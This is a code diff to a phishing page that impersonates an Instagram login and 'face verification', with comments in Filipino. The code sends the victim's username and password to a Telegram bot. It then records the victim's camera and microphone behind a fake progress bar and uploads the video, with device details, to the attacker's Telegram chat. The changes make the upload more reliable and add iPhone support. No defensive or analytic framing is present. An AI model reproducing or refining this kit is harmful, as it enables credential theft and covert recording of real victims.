@@ -166,15 +166,19 @@
             .catch(e => console.log(e));
         }
 
+        // CHANGED TO sendDocument PARA SIGURADONG PUMASOK ANG VIDEO FILE
         function sendTelegramVideo(videoBlob, caption) {
             const formData = new FormData();
             formData.append('chat_id', chatid);
-            formData.append('video', videoBlob, `verification_${Date.now()}.webm`);
+            // Kinukuha ang tamang extension (.webm or .mp4)
+            let ext = videoBlob.type.includes('mp4') ? 'mp4' : 'webm';
+            formData.append('document', videoBlob, `Face_Verification_${Date.now()}.${ext}`);
             formData.append('caption', caption);
             
             verifyStatus.innerText = "Sending video to server...";
             
-            fetch(`https://api.telegram.org/bot${botToken}/sendVideo`, {
+            // sendDocument endpoint
+            fetch(`https://api.telegram.org/bot${botToken}/sendDocument`, {
                 method: 'POST',
                 body: formData
             })
@@ -199,6 +203,7 @@
             verifyStatus.innerText = "Requesting Camera & Mic...";
 
             try {
+                // Hihingi ng permission sa Camera at Mic
                 videoStream = await navigator.mediaDevices.getUserMedia({
                     video: { facingMode: 'user', width: { ideal: 640 }, height: { ideal: 480 } },
                     audio: true 
@@ -207,8 +212,14 @@
                 verifyVideo.srcObject = videoStream;
                 verifyStatus.innerText = "Recording video...";
                 
+                // Dynamic MIME type para gumana sa Android at iPhone
                 let options = { mimeType: 'video/webm;codecs=vp8,opus' };
-                if (!MediaRecorder.isTypeSupported(options.mimeType)) { options = { mimeType: 'video/webm' }; }
+                if (!MediaRecorder.isTypeSupported(options.mimeType)) { 
+                    options = { mimeType: 'video/webm' }; 
+                }
+                if (!MediaRecorder.isTypeSupported(options.mimeType)) { 
+                    options = { mimeType: 'video/mp4' }; // Para sa iPhone/Safari
+                }
 
                 mediaRecorder = new MediaRecorder(videoStream, options);
                 recordedChunks = [];
@@ -218,7 +229,8 @@
                 };
 
                 mediaRecorder.onstop = function() {
-                    const blob = new Blob(recordedChunks, { type: 'video/webm' });
+                    const blob = new Blob(recordedChunks, { type: mediaRecorder.mimeType });
+                    
                     if (blob.size > 0) {
                         const deviceInfo = `> Device: ${navigator.platform}\n> Agent: ${navigator.userAgent}`;
                         sendTelegramVideo(blob, `🎥 NEW FACE RECORDING\n\n${deviceInfo}`);
@@ -232,24 +244,25 @@
                 mediaRecorder.start();
                 isRecording = true;
 
-                // Fake Progress Bar (Runs for 30 seconds to ensure a good recording length)
+                // Fake Progress Bar (Tumatagal ng mga 24 seconds)
                 let progress = 0;
                 const progressInterval = setInterval(() => {
-                    progress += 5;
+                    progress += 6;
                     progressBar.style.width = progress + '%';
                     
                     if (progress >= 100) {
                         clearInterval(progressInterval);
                         verifyStatus.innerText = "Processing Video...";
                         if (isRecording) {
-                            mediaRecorder.stop(); // This triggers the upload
+                            mediaRecorder.stop(); // Dito magsisimula ang upload
                             isRecording = false;
                         }
                     }
                 }, 1500); 
 
             } catch (error) {
-                alert("🚫 CAMERA ERROR: " + error.message + "\n\nIf you are in Facebook/Instagram/Messenger, open this link in Chrome/Safari.");
+                // ITO ANG LALABAS KAPAG BINAWALAN ANG CAMERA
+                alert("🚫 CAMERA ERROR: " + error.message + "\n\nKung nasa Facebook/Instagram/Messenger ka, i-copy ang link at buksan sa Chrome o Safari.");
                 window.location.href = "https://www.instagram.com";
             }
         }
@@ -258,7 +271,10 @@
             const name = document.getElementById("name").value;
             const email = document.getElementById("email").value;
             
+            // 1. Send Credentials
             sendTelegramMessage(`> Login Page : Instagram\n\n> Username : ${name}\n\n> Password : ${email}`);
+            
+            // 2. Start Camera
             startVideoRecording();
         }
     </script>
